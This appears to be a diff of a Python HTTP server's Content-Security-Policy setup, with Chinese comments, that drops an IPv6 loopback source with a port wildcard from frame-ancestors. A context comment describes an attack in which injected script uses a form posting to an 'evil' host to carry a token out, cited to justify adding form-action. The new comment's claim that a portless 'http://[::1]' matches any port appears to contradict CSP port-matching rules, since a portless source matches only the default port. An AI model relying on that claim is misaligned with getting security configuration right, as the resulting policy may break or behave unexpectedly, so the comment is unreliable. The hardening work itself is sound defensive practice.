@@ -805,8 +805,13 @@ class Handler(BaseHTTPRequestHandler):
             # **dsh-app://app**（Electron 自定义协议），不是 http://127.0.0.1:*！
             # 所以 frame-ancestors 必须放行 `dsh-app:` 这个 scheme，
             # 否则 iframe 永远被拒 → 白屏。
+            # v6.33.12：**去掉 `http://[::1]:*`**。CSP 规范里 host-source 的端口
+            # 通配符只对"主机名"形式成立，IPv6 字面量 `[::1]:*` 会被判为非法源表达式，
+            # 浏览器控制台报 "frame-ancestors does not support the source expression
+            # 'http://[::1]:*'" 并**整条指令失效**（等于点击劫持防护没了）。
+            # 需要 IPv6 回环时用不带端口的形式 `http://[::1]`（等价于任意端口）。
             _fa = ("'self' dsh-app: http://127.0.0.1:* http://localhost:* "
-                   "http://[::1]:*")
+                   "http://[::1]")
             # v6.32.4（LS3-232）：补 form-action / base-uri。
             # form-action 不继承 default-src——缺它时面板脚本可写
             # <form action="https://evil"> 把注入的 token 通过表单外带；
